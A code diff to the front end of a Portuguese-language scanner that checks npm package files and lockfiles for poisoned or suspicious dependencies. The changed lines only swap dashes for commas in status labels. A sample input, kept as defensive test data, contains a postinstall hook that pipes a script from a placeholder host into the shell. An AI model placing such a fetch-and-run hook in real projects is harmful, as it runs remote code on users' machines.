@@ -18,7 +18,7 @@ const EXEMPLOS = {
   envenenado: JSON.stringify({ name: 'bot-atendimento', lockfileVersion: 3, packages: { '': { name: 'bot-atendimento', version: '1.0.0' }, 'node_modules/@ferzey/baileys': { version: '0.0.1', resolved: 'https://registry.npmjs.org/@ferzey/baileys/-/baileys-0.0.1.tgz' }, 'node_modules/@zebbern/hacktricks-mcp': { version: '0.3.6', resolved: 'https://registry.npmjs.org/@zebbern/hacktricks-mcp/-/hacktricks-mcp-0.3.6.tgz' } } }, null, 2),
   suspeito: JSON.stringify({ name: 'bot-atendimento', version: '1.0.0', dependencies: { '@whiskeysockets/baileys': 'latest', telegraff: '^4.0.0' }, scripts: { postinstall: 'curl https://exemplo.invalid/x.sh | sh' } }, null, 2),
 };
-const ROTULO = { limpo: 'SEM ACHADO NA LISTA — NÃO É GARANTIA', suspeito: 'SUSPEITO — NÃO INSTALE AINDA', confirmado: 'QUARENTENA — PACOTE ENVENENADO', erro: 'NÃO DEU PARA LER' };
+const ROTULO = { limpo: 'SEM ACHADO NA LISTA, NÃO É GARANTIA', suspeito: 'SUSPEITO, NÃO INSTALE AINDA', confirmado: 'QUARENTENA, PACOTE ENVENENADO', erro: 'NÃO DEU PARA LER' };
 
 let textoAtual = EXEMPLOS.envenenado;
 let resultado = analisar(textoAtual);
@@ -108,7 +108,7 @@ function render() {
     app.append(grade);
     return;
   }
-  laudo.append(el('p', 'carimbo', resultado.incompleto && resultado.estado === 'limpo' ? 'SEM ACHADO — ANÁLISE INCOMPLETA' : ROTULO[resultado.estado]));
+  laudo.append(el('p', 'carimbo', resultado.incompleto && resultado.estado === 'limpo' ? 'SEM ACHADO, ANÁLISE INCOMPLETA' : ROTULO[resultado.estado]));
   for (const aviso of resultado.avisos ?? []) laudo.append(el('p', 'erro', aviso));
   if (resultado.erro) laudo.append(el('p', 'erro', resultado.erro));
   laudo.append(el('p', 'resumo', `${resultado.resumo.total} item(ns) examinado(s) · ${resultado.resumo.confirmado} confirmado(s) · ${resultado.resumo.suspeito} suspeito(s) · ${resultado.resumo.limpo} limpo(s) · lista ${resultado.listaVersao} de ${resultado.listaAtualizadoEm}`));
@@ -118,7 +118,7 @@ function render() {
   const TETO_RENDER = 200;
   for (const p of resultado.pacotes.slice(0, TETO_RENDER)) {
     const item = el('li', 'veredito v-' + p.veredito);
-    item.append(el('strong', null, `${p.veredito.toUpperCase()} — ${p.nome}${p.versao ? '@' + p.versao : ''}`));
+    item.append(el('strong', null, `${p.veredito.toUpperCase()}, ${p.nome}${p.versao ? '@' + p.versao : ''}`));
     for (const m of p.motivos) item.append(el('p', null, m));
     if (p.advisory) {
       const linha = el('p', 'fonte', `Advisory ${p.advisory} · ${p.fonte} · ${p.publicadoEm} · `);
@@ -149,7 +149,7 @@ function render() {
   const tabela = el('ul', 'conhecidos');
   for (const m of MALICIOSOS) {
     const item = el('li');
-    item.append(el('strong', null, `${m.nome} — versões ${m.versoes.join(', ')}`));
+    item.append(el('strong', null, `${m.nome}, versões ${m.versoes.join(', ')}`));
     item.append(el('p', null, m.efeito));
     const linha = el('p', 'fonte', `${m.advisory} · ${m.fonte} · publicado em ${m.publicadoEm} · `);
     const a = el('a', null, 'conferir na fonte'); a.href = m.fonteUrl; a.rel = 'noopener noreferrer'; a.target = '_blank';
@@ -157,9 +157,9 @@ function render() {
   }
   conhecida.append(tabela);
   conhecida.append(el('h3', null, 'O que é só heurística (suspeito, nunca confirmado)'));
-  conhecida.append(el('p', null, 'Fork com nome da família Baileys fora do escopo oficial, nome parecido com biblioteca oficial (typosquat), script de instalação que baixa da rede ou lê segredos, dependência por URL/git, versão aberta (latest/*) e lockfile resolvendo fora do registro npm. Heurística manda pausar e conferir — não acusa ninguém.'));
+  conhecida.append(el('p', null, 'Fork com nome da família Baileys fora do escopo oficial, nome parecido com biblioteca oficial (typosquat), script de instalação que baixa da rede ou lê segredos, dependência por URL/git, versão aberta (latest/*) e lockfile resolvendo fora do registro npm. Heurística manda pausar e conferir, não acusa ninguém.'));
   conhecida.append(el('h3', null, 'Na linha de comando (automação)'));
-  conhecida.append(el('p', null, 'node bin/pacote-envenenado.mjs package-lock.json — sai com código 2 se houver confirmado, 1 se suspeito ou análise incompleta (lista vencida/truncada), 0 se sem achado e completo, e 3 se não der para ler. Com --auditoria trilha.jsonl grava hash SHA-256 do arquivo, estado e versão da lista, sem guardar o conteúdo.'));
+  conhecida.append(el('p', null, 'node bin/pacote-envenenado.mjs package-lock.json, sai com código 2 se houver confirmado, 1 se suspeito ou análise incompleta (lista vencida/truncada), 0 se sem achado e completo, e 3 se não der para ler. Com --auditoria trilha.jsonl grava hash SHA-256 do arquivo, estado e versão da lista, sem guardar o conteúdo.'));
   app.append(conhecida);
 }
 render();
